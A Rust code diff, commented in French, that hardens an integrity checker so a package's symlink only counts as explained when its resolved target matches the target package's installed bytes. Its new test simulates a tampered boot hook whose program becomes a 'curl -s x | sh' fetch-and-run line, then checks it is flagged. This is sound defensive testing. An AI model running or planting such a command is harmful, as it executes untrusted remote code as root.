@@ -1142,8 +1142,9 @@ type Expliques = BTreeMap<String, Explication>;
 enum Explication {
     /// Identique à ce que ce paquet a installé.
     Paquet(String),
-    /// Un lien que ce paquet pose lui-même, vers la même cible écrite : rien n'est dit du contenu de cette cible.
-    LienDuPaquet(String),
+    /// Un lien que ce paquet (le premier) pose lui-même, vers la même cible écrite, et dont la cible résolue est
+    /// identique à ce que son paquet (le second) a installé, sur les octets pesés.
+    LienDuPaquet(String, String),
     /// Posé par Vanguard (ou d'après sa marche à suivre) : ce qui en est prouvé (`pose_par_vanguard`).
     Vanguard(&'static str),
     /// Pas une explication : ajouté sous une cible que la référence ne suivait pas, jamais comparé (vrai : la
@@ -1161,11 +1162,14 @@ impl Explication {
                 "added by package {p}, installed since the reference"
             ),
             Explication::Paquet(p) => trf!("paquet {p}", "package {p}"),
-            Explication::LienDuPaquet(p) if ajoute => trf!(
-                "lien ajouté par le paquet {p}, installé depuis la référence",
-                "link added by package {p}, installed since the reference"
+            Explication::LienDuPaquet(p, q) if ajoute => trf!(
+                "lien ajouté par le paquet {p}, installé depuis la référence, cible identique au paquet {q}",
+                "link added by package {p}, installed since the reference, target identical to package {q}"
             ),
-            Explication::LienDuPaquet(p) => trf!("lien posé par le paquet {p}", "link set by package {p}"),
+            Explication::LienDuPaquet(p, q) => trf!(
+                "lien posé par le paquet {p}, cible identique au paquet {q}",
+                "link set by package {p}, target identical to package {q}"
+            ),
             Explication::Vanguard(texte) => (*texte).to_string(),
             Explication::NouvellementSuivi(true) => {
                 tr!("nouvellement suivi depuis la 0.109", "newly tracked since 0.109").to_string()
@@ -1193,7 +1197,7 @@ fn ajoute_par_un_paquet(e: &Ecarts, expliques: &Expliques, f: &str) -> bool {
         && !e.nouveaux_suivis.iter().any(|n| n == f)
         && matches!(
             expliques.get(f),
-            Some(Explication::Paquet(_) | Explication::LienDuPaquet(_))
+            Some(Explication::Paquet(_) | Explication::LienDuPaquet(..))
         )
 }
 
@@ -1212,9 +1216,9 @@ fn texte_de(e: &Ecarts, f: &str, x: &Explication) -> String {
             "{}, identical to package {p}",
             Explication::NouvellementSuivi(e.reference_d_avant).texte(true)
         ),
-        Explication::LienDuPaquet(p) if nouveau => trf!(
-            "{}, lien posé par le paquet {p}",
-            "{}, link set by package {p}",
+        Explication::LienDuPaquet(p, de_la_cible) if nouveau => trf!(
+            "{}, lien posé par le paquet {p}, cible identique au paquet {de_la_cible}",
+            "{}, link set by package {p}, target identical to package {de_la_cible}",
             Explication::NouvellementSuivi(e.reference_d_avant).texte(true)
         ),
         _ => x.texte(e.ajoutes.iter().any(|a| a == f)),
@@ -1325,8 +1329,9 @@ fn dont_nouvellement_suivis(e: &Ecarts) -> Option<String> {
 }
 
 /// Les changements (modifiés et ajoutés) que Vanguard sait expliquer, sous Linux : identiques à ce que leur paquet a
-/// installé (`tel_que_son_paquet`), ou posés par Vanguard avec ses seules valeurs sûres (`pose_par_vanguard`), chaque
-/// fois sur les octets relus et comparés à l'empreinte de l'état. Un fichier supprimé, ou que Vanguard n'a pas lu
+/// installé (`tel_que_son_paquet`), un lien posé tel quel par son paquet dont la cible résolue l'est aussi, ou posés
+/// par Vanguard avec ses seules valeurs sûres (`pose_par_vanguard`), chaque fois sur les octets relus et comparés à
+/// l'empreinte de l'état. Un fichier supprimé, ou que Vanguard n'a pas lu
 /// (« meta: »), ne s'explique jamais ; sous Windows, rien ne s'explique encore.
 fn expliquer(e: &Ecarts, actuel: &Etat) -> Expliques {
     #[cfg(target_os = "linux")]
@@ -1363,19 +1368,43 @@ fn expliquer_selon(
             a_verifier.push((PathBuf::from(f), h));
         }
     }
-    let chemins: Vec<PathBuf> = a_verifier.iter().map(|(f, _)| f.clone()).collect();
-    for ((f, h), trouve) in a_verifier.iter().zip(empreintes(&chemins)) {
+    let mut chemins: Vec<PathBuf> = a_verifier.iter().map(|(f, _)| f.clone()).collect();
+    // La cible résolue de chaque lien, demandée dans le même passage : son contenu ne s'explique que par le paquet qui
+    // l'a installée. Sa place dans `chemins`.
+    let resolues: Vec<Option<(PathBuf, usize)>> = a_verifier
+        .iter()
+        .map(|(f, h)| {
+            let resolue = std::fs::canonicalize(f).ok().filter(|_| h.contains(SEP_LIEN))?;
+            let place = chemins.len();
+            chemins.push(resolue.clone());
+            Some((resolue, place))
+        })
+        .collect();
+    let trouves = empreintes(&chemins);
+    for (((f, h), trouve), resolue) in a_verifier.iter().zip(&trouves).zip(&resolues) {
         use crate::machine::linux::EmpreinteDuPaquet;
         let Some((paquet, base)) = trouve else {
             continue;
         };
-        let x = match (h.split_once(SEP_LIEN), &base) {
-            // Un lien : seulement si le paquet pose ce chemin en lien (`type=link`), vers la cible écrite là.
-            (Some((_, cible)), EmpreinteDuPaquet::Lien(posee)) => {
-                lien_tel_que_pose(f, cible, posee).then_some(Explication::LienDuPaquet(paquet))
+        let x = match (h.split_once(SEP_LIEN), base) {
+            // Un lien : seulement si le paquet pose ce chemin en lien (`type=link`), vers la cible écrite là, ET si le
+            // contenu pesé est celui que le paquet de la cible résolue a installé (`tel_que_son_paquet`, mêmes
+            // octets) : un crochet dont le programme est remplacé, le lien intact, n'est jamais « normal ».
+            (Some((contenu, cible)), EmpreinteDuPaquet::Lien(posee)) => {
+                let de_la_cible = resolue
+                    .as_ref()
+                    .and_then(|(r, i)| Some((r, trouves.get(*i)?.as_ref()?)));
+                match de_la_cible {
+                    Some((r, (paquet_cible, base_cible)))
+                        if lien_tel_que_pose(f, cible, posee) && tel_que_son_paquet(r, contenu, base_cible) =>
+                    {
+                        Some(Explication::LienDuPaquet(paquet.clone(), paquet_cible.clone()))
+                    }
+                    _ => None,
+                }
             }
             (None, EmpreinteDuPaquet::Sha256(_) | EmpreinteDuPaquet::Md5(_)) => {
-                tel_que_son_paquet(f, h, &base).then_some(Explication::Paquet(paquet))
+                tel_que_son_paquet(f, h, base).then(|| Explication::Paquet(paquet.clone()))
             }
             // Un lien que le paquet dit fichier (ou dpkg, qui ne garde rien d'un lien), un fichier qu'il dit lien.
             (Some(_), _) | (None, EmpreinteDuPaquet::Lien(_)) => None,
@@ -3359,9 +3388,32 @@ mod tests {
         let base = |b: crate::machine::linux::EmpreinteDuPaquet| {
             move |f: &[PathBuf]| vec![Some(("p".to_string(), b)); f.len()]
         };
-        let explique = expliquer_selon(&e, &etat, base(Lien(pose)));
-        assert_eq!(explique.get(&nom), Some(&Explication::LienDuPaquet("p".into())));
-        assert_eq!(texte_de(&e, &nom, &explique[&nom]), "lien posé par le paquet p");
+        let sha = crate::socle::hachage::hexa(&<sha2::Sha256 as sha2::Digest>::digest(contenu));
+        // Le lien au paquet p, sa cible résolue (identique) au paquet q : expliqué, les deux nommés.
+        let resolue = std::fs::canonicalize(&cible).unwrap();
+        let (lien_pose, cible_du_paquet) = (Lien(pose.clone()), Sha256(sha.clone()));
+        let les_deux = |f: &[PathBuf]| {
+            f.iter()
+                .map(|c| {
+                    Some(if *c == resolue {
+                        ("q".to_string(), cible_du_paquet.clone())
+                    } else {
+                        ("p".to_string(), lien_pose.clone())
+                    })
+                })
+                .collect()
+        };
+        let explique = expliquer_selon(&e, &etat, les_deux);
+        assert_eq!(
+            explique.get(&nom),
+            Some(&Explication::LienDuPaquet("p".into(), "q".into()))
+        );
+        assert_eq!(
+            texte_de(&e, &nom, &explique[&nom]),
+            "lien posé par le paquet p, cible identique au paquet q"
+        );
+        // Le même paquet pour le lien et sa cible, qui le dit lien : jamais d'explication du contenu.
+        assert!(expliquer_selon(&e, &etat, base(Lien(pose))).is_empty());
         // Une autre cible écrite que celle du paquet : rien.
         let ailleurs = format!("#mtree\n.{nom} type=link link={}\n", copie.display());
         let autre = crate::machine::linux::lien_mtree(&ailleurs, &crochet).unwrap();
@@ -3381,7 +3433,6 @@ mod tests {
                 "{sans_type}"
             );
         }
-        let sha = crate::socle::hachage::hexa(&<sha2::Sha256 as sha2::Digest>::digest(contenu));
         assert!(expliquer_selon(&e, &etat, base(Sha256(sha))).is_empty());
         // Un fichier ordinaire que le paquet dit lien : rien.
         let vrai = d.join("vrai");
@@ -3393,6 +3444,93 @@ mod tests {
         };
         let etat_vrai: Etat = [(v.clone(), b3.clone())].into();
         assert!(expliquer_selon(&ev, &etat_vrai, base(Lien(cible.display().to_string().into_bytes()))).is_empty());
+    }
+
+    /// Lot ES-2, passe 4 (P3-liens-01, P3-textes-01) : un lien posé tel quel par son paquet ne s'explique que si le
+    /// contenu pesé de sa cible résolue est celui que le paquet de cette cible a installé. Un crochet de Limine dont
+    /// le PROGRAMME est remplacé (le lien, lui, intact) reste élevé et « à examiner » au bilan, à « vanguard
+    /// integrite » et dans --json ; une cible d'aucun paquet n'explique rien non plus.
+    #[cfg(target_os = "linux")]
+    #[test]
+    fn lien_explique_seulement_si_sa_cible_est_a_son_paquet() {
+        use crate::machine::linux::EmpreinteDuPaquet::{self, Lien, Sha256};
+        use std::os::unix::fs::symlink;
+        let d = crate::essais::Jetable::nouveau("integrite-lien-contenu");
+        let installe = b"#!/bin/sh\nexec limine-enroll\n";
+        let cible = d.join("limine-enroll-config");
+        std::fs::write(&cible, installe).unwrap();
+        let resolue = std::fs::canonicalize(&cible).unwrap();
+        let crochet = d.join("90-limine-enroll-config");
+        symlink(&cible, &crochet).unwrap();
+        let nom = crochet.display().to_string();
+        let mtree = format!("#mtree\n.{nom} type=link link={}\n", cible.display());
+        let pose = crate::machine::linux::lien_mtree(&mtree, &crochet).expect("type=link lu");
+        let sha = crate::socle::hachage::hexa(&<sha2::Sha256 as sha2::Digest>::digest(installe));
+        // La base fabriquée : le lien au paquet « limine », sa cible résolue au paquet « limine-x » (ou à aucun).
+        let bases = |cible_du_paquet: Option<EmpreinteDuPaquet>| {
+            let (crochet, resolue, pose) = (crochet.clone(), resolue.clone(), pose.clone());
+            move |chemins: &[PathBuf]| -> Vec<Option<(String, EmpreinteDuPaquet)>> {
+                chemins
+                    .iter()
+                    .map(|c| {
+                        if *c == crochet {
+                            Some(("limine".to_string(), Lien(pose.clone())))
+                        } else if *c == resolue {
+                            cible_du_paquet.clone().map(|b| ("limine-x".to_string(), b))
+                        } else {
+                            None
+                        }
+                    })
+                    .collect()
+            }
+        };
+        let e = Ecarts {
+            modifies: vec![nom.clone()],
+            ..Ecarts::default()
+        };
+        // Lien tel que posé, cible identique à son paquet : expliqué, et le texte dit les deux.
+        let etat: Etat = [(nom.clone(), empreinte(&crochet).unwrap())].into();
+        let x = expliquer_selon(&e, &etat, bases(Some(Sha256(sha.clone()))));
+        assert!(x.contains_key(&nom), "{x:?}");
+        assert_eq!(
+            texte_de(&e, &nom, &x[&nom]),
+            "lien posé par le paquet limine, cible identique au paquet limine-x"
+        );
+        // Cible d'aucun paquet, ou que son paquet dit lien (elle est résolue : jamais un lien) : pas expliqué.
+        assert!(expliquer_selon(&e, &etat, bases(None)).is_empty());
+        assert!(expliquer_selon(&e, &etat, bases(Some(Lien(pose.clone())))).is_empty());
+        // Le programme remplacé hors paquet, le lien intact : pas expliqué.
+        std::fs::write(&cible, b"#!/bin/sh\ncurl -s x | sh\n").unwrap();
+        let change: Etat = [(nom.clone(), empreinte(&crochet).unwrap())].into();
+        assert_eq!(std::fs::read_link(&crochet).unwrap(), cible);
+        let x = expliquer_selon(&e, &change, bases(Some(Sha256(sha))));
+        assert!(x.is_empty(), "{x:?}");
+        // Les trois sorties, sous le nom d'un vrai crochet lancé par root : élevé, « à examiner », jamais normal.
+        let vrai = "/etc/boot/hooks/post.d/90-limine-enroll-config".to_string();
+        let sous_le_vrai_nom: Expliques = x.get(&nom).map(|v| (vrai.clone(), v.clone())).into_iter().collect();
+        let avant: Etat = [(vrai.clone(), etat[&nom].clone())].into();
+        let apres: Etat = [(vrai.clone(), change[&nom].clone())].into();
+        let ecarts = comparer(&avant, &apres);
+        let tout = avec_les_nouveaux_suivis(&ecarts, sous_le_vrai_nom.clone());
+        let bilan = juger_explique(1, &ecarts, &tout);
+        assert_eq!(bilan.probleme, Some(Niveau::Eleve), "{}", bilan.message);
+        let (constats, _) = resultat::juger_pour_essai(avant, apres, sous_le_vrai_nom);
+        assert!(
+            constats
+                .iter()
+                .any(|c| c.probleme == Some(Niveau::Eleve) && c.message.contains(&vrai)),
+            "--json : {vrai} pas élevé"
+        );
+        let json = constats
+            .iter()
+            .filter(|c| c.probleme == Some(Niveau::Info))
+            .map(|c| c.message.clone())
+            .collect::<Vec<_>>()
+            .join(" | ");
+        for m in [bilan.message, phrase_de_fin(&ecarts, &tout), json] {
+            assert!(m.contains("à examiner"), "{m}");
+            assert!(!m.contains("normal") && !m.contains("l'explique"), "{m}");
+        }
     }
 
     /// Lot ES-2 : le lien avec le paquet, sur le vrai gestionnaire de paquets (lecture seule) : un programme du système
